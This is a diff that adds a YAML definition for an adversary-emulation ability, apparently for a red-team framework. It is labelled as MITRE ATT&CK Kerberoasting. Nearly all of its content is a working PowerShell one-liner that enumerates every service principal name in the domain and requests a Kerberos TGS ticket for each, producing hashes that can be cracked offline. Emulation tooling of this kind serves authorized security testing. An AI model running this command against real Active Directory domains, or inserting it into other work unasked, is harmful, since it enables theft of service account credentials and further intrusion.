@@ -1,0 +1,13 @@
+---
+- id: c0ffee05-ad05-4000-b005-requesttgs0
+  name: Request TGS Tickets for SPNs (Kerberoast)
+  description: Request Kerberos TGS tickets for all SPN accounts - the hash can be cracked offline
+  tactic: credential-access
+  technique:
+    attack_id: T1558.003
+    name: "Steal or Forge Kerberos Tickets: Kerberoasting"
+  platforms:
+    windows:
+      psh:
+        command: |
+          Add-Type -AssemblyName System.IdentityModel ; $domain = (Get-ADDomain).DNSRoot ; setspn.exe -T $domain -Q */* | Select-String '^CN' -Context 0,1 | ForEach-Object { $spn = $_.Context.PostContext[0].Trim() ; Write-Host "Requesting TGS for: $spn" ; try { New-Object System.IdentityModel.Tokens.KerberosRequestorSecurityToken -ArgumentList $spn ; Write-Host "  -> SUCCESS" } catch { Write-Host "  -> FAILED: $_" } }
